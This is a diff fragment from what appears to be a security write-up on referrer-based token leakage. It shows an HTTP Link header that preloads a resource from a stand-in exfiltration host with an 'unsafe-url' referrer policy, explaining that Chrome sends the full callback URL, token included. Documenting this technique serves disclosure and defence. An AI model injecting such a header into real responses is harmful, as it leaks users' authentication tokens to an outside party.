@@ -105,7 +105,7 @@ HTTP/1.1 200 OK
 Link: <https://exfil.com/log>; rel="preload"; as="image"; referrerpolicy="unsafe-url"
 ```
 
-Chrome fetches linked resource with full referrer URL → leaks tokens from `/auth/callback?token=<REDACTED>
+Chrome fetches linked resource with full referrer URL → leaks tokens from `/auth/callback?token=secret`.
 
 ---
 
